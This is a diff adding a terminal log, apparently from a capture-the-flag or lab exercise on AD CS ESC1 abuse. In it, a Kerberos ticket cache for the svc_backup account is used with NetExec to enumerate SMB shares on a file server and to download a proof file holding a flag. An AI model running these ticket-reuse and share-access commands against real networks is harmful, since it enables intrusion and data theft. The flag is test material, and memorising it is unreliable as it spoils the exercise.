@@ -1,0 +1,26 @@
+$ export KRB5CCNAME=svc_backup.ccache
+$ nxc smb 10.30.5.22 -k --use-kcache -d corp.nwfin.local --shares
+SMB         10.30.5.22      445    FS02             [*] Windows Server 2019 Build 17763 x64 (name:FS02) (domain:corp.nwfin.local) (signing:False) (SMBv1:None)
+SMB         10.30.5.22      445    FS02             [+] corp.nwfin.local\svc_backup from ccache
+SMB         10.30.5.22      445    FS02             [*] Enumerated shares
+SMB         10.30.5.22      445    FS02             Share           Permissions     Remark
+SMB         10.30.5.22      445    FS02             -----           -----------     ------
+SMB         10.30.5.22      445    FS02             ADMIN$                          Remote Admin
+SMB         10.30.5.22      445    FS02             backup-prod     READ
+SMB         10.30.5.22      445    FS02             badge-export    READ
+SMB         10.30.5.22      445    FS02             C$                              Default share
+SMB         10.30.5.22      445    FS02             IPC$            READ            Remote IPC
+$ nxc smb 10.30.5.22 -k --use-kcache -d corp.nwfin.local --share backup-prod
+SMB         10.30.5.22      445    FS02             [*] Windows Server 2019 Build 17763 x64 (name:FS02) (domain:corp.nwfin.local)
+SMB         10.30.5.22      445    FS02             [+] corp.nwfin.local\svc_backup from ccache
+SMB         10.30.5.22      445    FS02             [*] Enumerated file listings for \\FS02\backup-prod
+drwxr-xr-x               2026-11-14 03:00:12 .
+-rw-r--r--    1843       2026-11-14 03:00:12 operator-runbook.md
+-rw-r--r--      61       2026-11-28 22:10:47 esc1-proof.txt
+$ nxc smb 10.30.5.22 -k --use-kcache -d corp.nwfin.local --share backup-prod --get-file 'esc1-proof.txt' ./esc1-proof.txt
+SMB         10.30.5.22      445    FS02             [*] Enumerated file listings for \\FS02\backup-prod
+SMB         10.30.5.22      445    FS02             [+] corp.nwfin.local\svc_backup from ccache
+SMB         10.30.5.22      445    FS02             [*] Copying 'esc1-proof.txt' to './esc1-proof.txt'
+SMB         10.30.5.22      445    FS02             [+] File 'esc1-proof.txt' downloaded
+$ cat esc1-proof.txt
+flag{adcs_esc1_svcbackup_41be}
